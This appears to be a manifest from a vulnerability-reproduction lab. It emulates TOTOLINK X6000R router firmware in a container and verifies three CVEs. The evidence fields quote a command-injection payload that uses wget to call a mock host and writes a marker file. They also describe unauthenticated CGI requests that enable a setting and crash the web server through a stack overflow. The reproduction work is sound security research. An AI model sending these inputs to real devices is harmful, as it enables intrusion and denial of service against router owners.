@@ -1,0 +1,190 @@
+{
+  "schema": 1,
+  "software": "TOTOLINK X6000R",
+  "version": "V9.4.0cu.1360_B20241207",
+  "images": [
+    {
+      "role": "firmware",
+      "tag": "x6000r_full:9.4.0cu.1360",
+      "digest": "sha256:d851c3087cc898e544f47d05087992b64287260f8eccc3fd80c8ce224575e8b2",
+      "fidelity": "rootfs-userspace",
+      "firmware": {
+        "vendor": "TOTOLINK",
+        "product": "X6000R (hardware model IP04499 / C8380R; MediaTek MT7981 SPI 16M256M, aarch64)",
+        "version": "V9.4.0cu.1360_B20241207",
+        "filename": "TOTOLINK_C8380R_X6000R_IP04499_MT7981_SPI_16M256M_V9.4.0cu.1360_B20241207_ALL.web",
+        "source": "https://www.totolink.net/data/upload/20250328/7a1a804767bc5b1196c480f62c40a20e.rar (official TOTOLINK download page /home/menu/detail/menu_listtpl/download/id/247/ids/36.html, item X6000R_Firmware V9.4.0cu.1360_B20241207; live site now 404 after site restructure, fetched from Internet Archive snapshot https://web.archive.org/web/20250729182714id_/https://www.totolink.net/data/upload/20250328/7a1a804767bc5b1196c480f62c40a20e.rar ; rar sha256 860170d2bd6d3c687a330098beaf13d07799d2fdec5e900b5dad3e5ab7f65c03). Inside the rar: TOTOLINK_C8380R_X6000R_IP04499_MT7981_SPI_16M256M_V9.4.0cu.1360_B20241207_ALL.web (sha256 32f11a6f07b1d8e8598ae1a028d9dca58096a7d3b8e0677f5285db3672e051b6, matches the firmware SHA-256 quoted in the vulnerability reports for CVE-2026-156603/156604/156350).",
+        "sha256": "32f11a6f07b1d8e8598ae1a028d9dca58096a7d3b8e0677f5285db3672e051b6",
+        "rootfs_sha256": "44cb6f18ed3993f9b9c6029f9e4b2a68828390dfbd03ad7835379b900c4081f8",
+        "extraction_tool": "7-Zip 23.01 (static 7zz) for the .rar; custom Python slice at offset 0x2E0000 (file offset 3014656) length bytes_used=11110318 -> rootfs.squashfs (squashfs 4.0, xz, 2723 inodes) + work/extract_rootfs.py using PySquashfsImage 0.9.0 (2330 files, 255 symlinks, 136 dirs, 1 device node skipped, no escaping symlinks)",
+        "modifications": [
+          "加入 /emu/busybox（x86_64 busybox:musl 1.38.0 静态，sha256 3d366d1a2e500f188f0fe72e5fa2020db800c3f1654c697e55026c565f642a42）与 /emu/bin/ 下 64 个 applet 符号链接（sh,mkdir,rm,touch,ls,date,sleep,cat,echo,wget,chmod,...），供 /entrypoint.sh 与 system() shell 使用；rootfs 内 2330 个普通文件、255 个符号链接除下面明确列出的 /bin/sh 外保持原厂内容，未删除或裁剪任何文件",
+          "加入 /emu/qemu-aarch64-static（qemu-user 7.2.22，Debian qemu-user-static 7.2+dfsg-7+deb12u18+b3，x86_64 静态，sha256 4f55e2e88dc05dc0f619562d5795b8eb25ed2ad2547504fb4835207a6911c350），用于运行原厂 AArch64 musl 二进制 /usr/sbin/shttpd、/usr/sbin/cloudupdate_check、/sbin/tcpcheck、/sbin/uci；不注册宿主 binfmt，不使用 --privileged/--cap-add/--device/--network host",
+          "/bin/sh 由原厂符号链接（-> busybox，AArch64）改为 -> /emu/busybox（x86_64 busybox sh）：qemu-user 在未注册 binfmt_misc 时无法嵌套 execve AArch64 ELF，而 cloudupdate_check 经 system(\"/bin/sh -c ...\") 执行命令串；原厂 /bin/busybox（AArch64）保留在镜像内",
+          "加入 /emu/bin/tcpcheck 与 /emu/bin/uci 两个 shim 脚本（#!/emu/busybox sh; exec /emu/qemu-aarch64-static /sbin/tcpcheck|/sbin/uci \"$@\"）：libcscommon 的 tcpcheck_net 与 uci 调用是经 system() 按 PATH 查找的，在 qemu-user 下需要 shim 重新以 qemu 启动原厂 AArch64 可执行文件（/sbin/crpc 等未 shim 的工具仍会因嵌套 execve 失败，见 limitations）",
+          "新增 /entrypoint.sh（PID1 手写启动）：mkdir -p /var/log /var/run /var/lock /var/cste，删除并重建空会话存储 /var/cste/temp_status（等价 /usr/bin/cs_init 的 mkdir -p /tmp/cste; touch /var/cste/temp_status；本 rootfs 中 /var -> tmp），随后 exec /emu/qemu-aarch64-static /usr/sbin/shttpd -root /web -ports 80（与厂商 /etc/init.d/shttpd 命令行一致）；不执行 OpenWrt rcS/procd、/usr/bin/cs_init、mngTimer，也不自动运行 cloudupdate_check；entrypoint 在 exec shttpd 前 export PATH=/emu/bin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin，使厂商二进制经 system()/doSystem() 发出的 uci、tcpcheck、chmod、wget 等命令按 PATH 命中 /emu/bin 的 x86_64 applet 与 shim（而不是落到不可嵌套 exec 的 AArch64 原厂符号链接）",
+          "镜像 FROM scratch，仅加入上述 /emu/*、/entrypoint.sh 与 /bin/sh 改动；容器运行时 /dev、/proc、/sys 与 /etc/{hosts,hostname,resolv.conf} 由 Docker 挂载并覆盖 rootfs 同名路径",
+          "etc/config/cloudupdate 等所有 etc/config/* 保持原厂值（cloud_update_host 仍为 http://update.totolink.cn/device/upgrade/check）；CVE-2026-156603 复现时由 PoC 在运行期经 docker exec 把该值改指向宿主机 mock 服务（仅容器可写层，不改镜像）"
+        ],
+        "requested_version": "V9.4.0cu.1360_B20241207",
+        "fallback": false,
+        "restart": true
+      },
+      "emulation": {
+        "mode": "qemu-user",
+        "arch": "aarch64",
+        "limitations": [
+          "qemu-user 用户态仿真，不是整机仿真：无 guest 内核、无设备树（.web 开头的 FDT 未启动）、无内核模块（MT7981 平台/switch/无线驱动无法加载）",
+          "无 MTD/闪存分区（/dev/mtd*、factory/ART 分区）：无出厂 MAC/序列号/wifi 校准数据，读 /proc/mtd 的厂商工具（cs mac 等）不可用；Web 显示的 MAC/配置来自 etc/config 的出厂配置值",
+          "仅启动厂商 Web 服务 /usr/sbin/shttpd；OpenWrt rcS/procd 与 /etc/init.d/* 中的其它守护进程（dropbear、dnsmasq、odhcpd、easymesh、wifi 等）、/usr/bin/cs_init、/usr/bin/mngTimer 以及 cloudupdate_check 周期任务未运行；/var/cste/temp_status 由 entrypoint 预创建（设备上由 cs_init 创建）",
+          "/bin/sh 被替换为 x86_64 busybox sh（见 firmware.modifications）：qemu-user 未注册 binfmt_misc 时 system() 的 /bin/sh 无法加载 AArch64 ELF；因此 system() 命令串在 x86_64 shell 中执行，且依赖 entrypoint 导出的 PATH（/emu/bin 优先）命中 x86_64 applet 或 tcpcheck/uci shim。嵌套 execve 的原厂 AArch64 可执行文件（如 /sbin/crpc、/usr/bin/lktos_reload 等未被 shim 的）无法在无 binfmt 环境下执行，相关命令会失败",
+          "cloudupdate_check 的联网自检 tcpcheck_net 对 6 个硬编码公网 DNS IP（8.8.8.8 / 9.9.9.9 / 8.8.4.4 / 208.67.220.220 / 114.114.114.114 / 208.67.222.222）的 TCP 53 做探测，容器需外网 TCP/53 可达才会进入更新检查流程；本次环境实测可达（tcpcheck 输出 '8.8.8.8:53 is alive'）。复现时不访问 update.totolink.cn（PoC 把 cloud_update_host 运行期指向宿主 mock 服务）",
+          "无无线射频、无交换机/PoE 端口、无硬件 ioctl/看门狗/LED：涉及接口、射频、流量统计、云端回调的 handler 可能失败或返回出厂默认值",
+          "Docker 运行时挂载 /dev（含 /dev/urandom，shttpd 启动时据此生成 session_id）、/proc、/sys 与 /etc/{hosts,hostname,resolv.conf}，覆盖 rootfs 同名路径；容器内进程以 root 运行",
+          "无持久化卷：容器重启/重建后 /tmp（=/var）清空，/var/cste/temp_status 每次启动重建；PoC 运行期对 etc/config/cloudupdate 与 /var/cste/temp_status 的改动只存在于容器可写层，重建容器即回到出厂态"
+        ]
+      },
+      "checks": [
+        {
+          "name": "web-index",
+          "protocol": "http",
+          "port": 80,
+          "path": "/index.html",
+          "method": "GET",
+          "expect_code": 200,
+          "expect_body": "login.html"
+        },
+        {
+          "name": "web-root-redirect",
+          "protocol": "http",
+          "port": 80,
+          "path": "/",
+          "method": "GET",
+          "expect_code": 302
+        },
+        {
+          "name": "cgi-device-version",
+          "protocol": "http",
+          "port": 80,
+          "path": "/cgi-bin/cstecgi.cgi",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": "{\"topicurl\":\"getSysStatusCfg\"}",
+          "expect_code": 200,
+          "expect_body": "V9.4.0cu.1360"
+        },
+        {
+          "name": "cgi-auth-required",
+          "protocol": "http",
+          "port": 80,
+          "path": "/cgi-bin/cstecgi.cgi",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": "{\"topicurl\":\"getWizardCfg\"}",
+          "expect_code": 200,
+          "expect_body": "token invalid"
+        },
+        {
+          "name": "tcp-80",
+          "protocol": "tcp",
+          "port": 80
+        }
+      ],
+      "tar_sha256": "d95953387686396b328db0475606668c9d3d816244d5f3adb36dce292162f8f4",
+      "tar_bytes": 66081792,
+      "verification": {
+        "ok": true,
+        "image_digest": "sha256:d851c3087cc898e544f47d05087992b64287260f8eccc3fd80c8ce224575e8b2",
+        "verified_at": "2026-12-22T18:09:51Z",
+        "checks_total": 5,
+        "checks_passed": 5,
+        "results": [
+          {
+            "name": "web-index",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "web-root-redirect",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 302"
+          },
+          {
+            "name": "cgi-device-version",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "cgi-auth-required",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "tcp-80",
+            "ok": true,
+            "protocol": "tcp",
+            "port": 80,
+            "observed": "tcp connect ok"
+          }
+        ],
+        "restart_ok": true
+      }
+    }
+  ],
+  "cves": [
+    {
+      "id": "CVE-2026-156603",
+      "verdict": "PASS",
+      "evidence": "cloudupdate_check system('wget -O /tmp/update.sh <url> -q') command injection: mock update response url 'http://172.17.0.1:18081/dummy; wget -q -O /dev/null http://172.17.0.1:18081/oob?n=RV-5db4a85ae73613c3edc93805; echo RV-5db4a85ae73613c3edc93805 > /tmp/injected_marker ;' executed in the container (GET /oob?n=RV-5db4a85ae73613c3edc93805 received by mock server; /tmp/injected_marker contains the nonce); benign control url only fetched /dummy with no /oob and no marker",
+      "verified_on": "sha256:d851c3087cc898e544f47d05087992b64287260f8eccc3fd80c8ce224575e8b2",
+      "verified_at": "2026-12-22T18:10:10Z",
+      "nonce": "RV-5db4a85ae73613c3edc93805",
+      "poc": "poc/cve-2026-156603.py",
+      "pcap": "evidence/CVE-2026-156603.pcap",
+      "pcap_sha256": "e06ac3c43c60579015b0cd86f085d9aa16139ec21b90638803200a2a92fa933b",
+      "pcap_packets": 50,
+      "report": "REPORT-CVE-2026-156603.md",
+      "title": "TOTOLINK X6000R V9.4.0cu.1360_B20241207 /usr/sbin/cloudupdate_check cloud-update response command injection"
+    },
+    {
+      "id": "CVE-2026-156350",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /cgi-bin/cstecgi.cgi {\"topicurl\":\"getCrpcConfig\"} returns {\"status\":\"1\",\"url\":\"http://www.carystudio.com/router/wechatmanage/routerurl?url=\",\"newPhoneUi\":1} (no cookie/token) and persistently flips system.crpc.enable 0 -> 1 in /etc/config/system; same request to auth-flagged getWizardCfg returns {\"errcode\":-1,\"errmsg\":\"token invalid\"} and enable was 0 before the call",
+      "verified_on": "sha256:d851c3087cc898e544f47d05087992b64287260f8eccc3fd80c8ce224575e8b2",
+      "verified_at": "2026-12-22T18:11:28Z",
+      "nonce": "RV-981d7b257ace6eae0e3900ee",
+      "poc": "poc/cve-2026-156350.py",
+      "pcap": "evidence/CVE-2026-156350.pcap",
+      "pcap_sha256": "ce6d815187dba92fd731b17baa0ad5b32b0f50600150d4d0d7b484a7247b8299",
+      "pcap_packets": 24,
+      "report": "REPORT-CVE-2026-156350.md",
+      "title": "TOTOLINK X6000R V9.4.0cu.1360_B20241207 /cgi-bin/cstecgi.cgi getCrpcConfig unauthenticated CRPC enable (shttpd)"
+    },
+    {
+      "id": "CVE-2026-156604",
+      "verdict": "PASS",
+      "evidence": "unauthenticated /cgi-bin/cstecgi.cgi delVpnAccountCfg with 69 delRuleN fields (after 69 unauthenticated setVpnAccountCfg requests seeded 69 ppp_user login accounts) kills the forked request child with SIGSEGV (musl __stack_chk_fail NULL write after arr[68] overwrote the stack canary at sp+0x178; qemu -strace shows SIGSEGV si_addr=NULL and parent SIGCHLD si_status=11) and returns no HTTP response, while the 68-field control returns HTTP 200 {\"success\":true} and the listener keeps serving getSysStatusCfg HTTP 200",
+      "verified_on": "sha256:d851c3087cc898e544f47d05087992b64287260f8eccc3fd80c8ce224575e8b2",
+      "verified_at": "2026-12-22T18:21:59Z",
+      "nonce": "RV-6db0fdf2be872baae9b4afad",
+      "poc": "poc/cve-2026-156604.py",
+      "pcap": "evidence/CVE-2026-156604.pcap",
+      "pcap_sha256": "125dc6a573a8848df3b0bba01b840bae41b14740422905befdb3e116f2a5bce2",
+      "pcap_packets": 1642,
+      "report": "REPORT-CVE-2026-156604.md",
+      "title": "TOTOLINK X6000R V9.4.0cu.1360_B20241207 /usr/sbin/shttpd delVpnAccountCfg unauthenticated stack buffer overflow (CWE-121)"
+    }
+  ]
+}
